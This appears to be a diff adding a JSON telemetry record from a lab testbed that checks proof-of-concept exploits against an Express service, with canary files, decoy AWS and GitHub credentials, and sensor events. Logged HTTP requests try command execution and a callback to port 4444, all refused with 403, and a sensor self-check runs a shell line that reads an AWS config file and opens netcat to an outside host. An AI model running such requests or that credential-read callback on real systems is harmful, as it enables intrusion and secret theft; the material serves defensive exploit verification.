@@ -1,0 +1,435 @@
+{
+  "schema_version": 2,
+  "run_id": "20261121T000250Z-tb-express-alpine-83ce04",
+  "cve_id": "tb-express-alpine",
+  "poc_ref": "testbed:declared-endpoint",
+  "target_hosts": [
+    "10.89.0.3"
+  ],
+  "researcher_host": "10.89.0.5",
+  "service_binaries": [
+    "node"
+  ],
+  "listeners": [],
+  "canaries": {
+    "/pyre-canary/canary.txt": "PYRE-CANARY-70b0f6430126e8bd",
+    "/app/data/secret.txt": "PYRE-CANARY-c3fbc86d511fe376"
+  },
+  "honeytokens": {
+    "ssh_private_key": "PYREHTprYWv9wXFKP7LBAEx5t4",
+    "aws_access_key_id": "AKIAWVTROD5T7XXU1WT9",
+    "aws_secret_access_key": "CJdgskydb/8LYmH7h3jesLZbgJMkYHga6c97Th+Z",
+    "github_token": "ghp_LvzKZaMkio9xGPO9W4WpNifKEURADfyLUO9W",
+    "github_token_env": "ghp_sRKOtTEDcBs6zxEa8qOBmkRFxBf25e8X5w8g",
+    "git_credentials": "ghp_ZvYKzHUBPc5OQiEtWychYdWE1ETlV6zTjN9K"
+  },
+  "honeytoken_paths": [
+    "/home/alice/.aws/config",
+    "/home/alice/.aws/credentials",
+    "/home/alice/.bash_history",
+    "/home/alice/.config/gh/hosts.yml",
+    "/home/alice/.git-credentials",
+    "/home/alice/.gitconfig",
+    "/home/alice/.ssh/id_rsa",
+    "/home/alice/.ssh/id_rsa.pub",
+    "/home/alice/.ssh/known_hosts"
+  ],
+  "researcher_workdir": "/work",
+  "lab_hosts": [
+    "10.89.0.2"
+  ],
+  "allowed_egress": [
+    "198.51.100.20"
+  ],
+  "target_fs_noise": [],
+  "researcher_fs_noise": [],
+  "sensor_check": {
+    "researcher_ok": true,
+    "target_ok": true,
+    "detail": "r_exec=✓, r_file=✓, r_conn=✓, t_exec=✓"
+  },
+  "events": [
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": 0.06,
+      "pid": 1410318,
+      "ppid": null,
+      "binary": "/usr/bin/python3",
+      "args": [
+        "/usr/bin/python3",
+        "poc.py",
+        "http://10.89.0.3:3000"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQ0NjAxMTgxMzUyNToxNDEwMzE4"
+    },
+    {
+      "role": "researcher",
+      "kind": "connect",
+      "ts": 0.298,
+      "pid": 1410318,
+      "ppid": null,
+      "binary": "/usr/bin/python3",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": "10.89.0.3:3000",
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQ0NjAxMTgxMzUyNToxNDEwMzE4"
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": 0.298,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.3:3000",
+      "data": "GET /vuln/exec?cmd=id HTTP/1.1\r\nAccept-Encoding: identity\r\nHost: 10.89.0.3:3000\r\nUser-Agent: Python-urllib/3.12\r\nConnection: close\r\n\r\n",
+      "attrs": {},
+      "detail": "researcher → target",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "target",
+      "kind": "flow",
+      "ts": 0.298,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.5:51704",
+      "data": "HTTP/1.1 403 Forbidden\r\nX-Powered-By: Express\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 10\r\nETag: W/\"a-VoIwdsUS8obIfgCYmWbul5SI2T8\"\r\nDate: Sat, 21 Nov 2026 00:03:04 GMT\r\nConnection: close\r\n\r\nforbidden\n",
+      "attrs": {},
+      "detail": "target → researcher",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": 0.298,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.3:3000",
+      "data": "GET /vuln/exec?cmd=id HTTP/1.1\r\nAccept-Encoding: identity\r\nHost: 10.89.0.3:3000\r\nUser-Agent: Python-urllib/3.12\r\nConnection: close\r\n\r\n",
+      "attrs": {},
+      "detail": "researcher → target",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "target",
+      "kind": "flow",
+      "ts": 0.298,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.5:51704",
+      "data": "HTTP/1.1 403 Forbidden\r\nX-Powered-By: Express\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 10\r\nETag: W/\"a-VoIwdsUS8obIfgCYmWbul5SI2T8\"\r\nDate: Sat, 21 Nov 2026 00:03:04 GMT\r\nConnection: close\r\n\r\nforbidden\n",
+      "attrs": {},
+      "detail": "target → researcher",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": 0.305,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.3:3000",
+      "data": "GET /vuln/connect?host=198.51.100.20&port=4444&data=callback HTTP/1.1\r\nAccept-Encoding: identity\r\nHost: 10.89.0.3:3000\r\nUser-Agent: Python-urllib/3.12\r\nConnection: close\r\n\r\n",
+      "attrs": {},
+      "detail": "researcher → target",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "target",
+      "kind": "flow",
+      "ts": 0.305,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.5:51720",
+      "data": "HTTP/1.1 403 Forbidden\r\nX-Powered-By: Express\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 10\r\nETag: W/\"a-VoIwdsUS8obIfgCYmWbul5SI2T8\"\r\nDate: Sat, 21 Nov 2026 00:03:04 GMT\r\nConnection: close\r\n\r\nforbidden\n",
+      "attrs": {},
+      "detail": "target → researcher",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": 0.305,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.3:3000",
+      "data": "GET /vuln/connect?host=198.51.100.20&port=4444&data=callback HTTP/1.1\r\nAccept-Encoding: identity\r\nHost: 10.89.0.3:3000\r\nUser-Agent: Python-urllib/3.12\r\nConnection: close\r\n\r\n",
+      "attrs": {},
+      "detail": "researcher → target",
+      "raw_ref": "pcap"
+    },
+    {
+      "role": "target",
+      "kind": "flow",
+      "ts": 0.305,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "10.89.0.5:51720",
+      "data": "HTTP/1.1 403 Forbidden\r\nX-Powered-By: Express\r\nContent-Type: text/html; charset=utf-8\r\nContent-Length: 10\r\nETag: W/\"a-VoIwdsUS8obIfgCYmWbul5SI2T8\"\r\nDate: Sat, 21 Nov 2026 00:03:04 GMT\r\nConnection: close\r\n\r\nforbidden\n",
+      "attrs": {},
+      "detail": "target → researcher",
+      "raw_ref": "pcap"
+    }
+  ],
+  "baseline_events": [
+    {
+      "role": "target",
+      "kind": "exec",
+      "ts": -8.638,
+      "pid": 1409806,
+      "ppid": null,
+      "binary": "/usr/bin/node",
+      "args": [
+        "/usr/bin/node",
+        "server.js"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQzNzMxMzcyNzkyNjoxNDA5ODA2"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": -8.585,
+      "pid": 1409806,
+      "ppid": null,
+      "binary": "/usr/bin/node",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/sys/fs/cgroup/memory.max",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQzNzMxMzcyNzkyNjoxNDA5ODA2"
+    },
+    {
+      "role": "target",
+      "kind": "file_open",
+      "ts": -8.585,
+      "pid": 1409806,
+      "ppid": null,
+      "binary": "/usr/bin/node",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/sys/fs/cgroup/memory.high",
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQzNzMxMzcyNzkyNjoxNDA5ODA2"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -3.047,
+      "pid": 1410142,
+      "ppid": null,
+      "binary": "/usr/bin/sleep",
+      "args": [
+        "/usr/bin/sleep",
+        "infinity"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {},
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQ0MjkwNDE0NTIzOToxNDEwMTQy"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -2.975,
+      "pid": 1410242,
+      "ppid": null,
+      "binary": "/usr/bin/sh",
+      "args": [
+        "/usr/bin/sh",
+        "-c",
+        ": pyre-sensor-r-37359b16; cat /home/alice/.aws/config >/dev/null; nc -w 2 203.0.113.1 4444 </dev/null; true"
+      ],
+      "ancestors": [
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQ0Mjk3NjI1NTQ4OToxNDEwMjQy"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -2.956,
+      "pid": 1410248,
+      "ppid": null,
+      "binary": "/usr/bin/cat",
+      "args": [
+        "/usr/bin/cat",
+        "/home/alice/.aws/config"
+      ],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQ0Mjk5NTAzODUxMDoxNDEwMjQ4"
+    },
+    {
+      "role": "researcher",
+      "kind": "file_open",
+      "ts": -2.942,
+      "pid": 1410248,
+      "ppid": null,
+      "binary": "/usr/bin/cat",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": "/home/alice/.aws/config",
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQ0Mjk5NTAzODUxMDoxNDEwMjQ4"
+    },
+    {
+      "role": "researcher",
+      "kind": "exec",
+      "ts": -2.94,
+      "pid": 1410249,
+      "ppid": null,
+      "binary": "/usr/bin/nc",
+      "args": [
+        "/usr/bin/nc",
+        "-w",
+        "2",
+        "203.0.113.1",
+        "4444"
+      ],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": null,
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQ0MzAxMTYwNzM4NDoxNDEwMjQ5"
+    },
+    {
+      "role": "researcher",
+      "kind": "connect",
+      "ts": -2.922,
+      "pid": 1410249,
+      "ppid": null,
+      "binary": "/usr/bin/nc",
+      "args": [],
+      "ancestors": [
+        "/usr/bin/sh",
+        "/usr/bin/containerd-shim-runc-v2"
+      ],
+      "path": null,
+      "dst": "203.0.113.1:4444",
+      "data": null,
+      "attrs": {
+        "pyre_marker": true
+      },
+      "detail": "",
+      "raw_ref": "tetragon:MTVlYThjOWJjYTJiOjI2NTQ0MzAxMTYwNzM4NDoxNDEwMjQ5"
+    },
+    {
+      "role": "researcher",
+      "kind": "flow",
+      "ts": -0.919,
+      "pid": null,
+      "ppid": null,
+      "binary": null,
+      "args": [],
+      "ancestors": [],
+      "path": null,
+      "dst": "203.0.113.1:4444",
+      "data": "",
+      "attrs": {},
+      "detail": "captured by gateway",
+      "raw_ref": "gateway"
+    }
+  ],
+  "control": null
+}
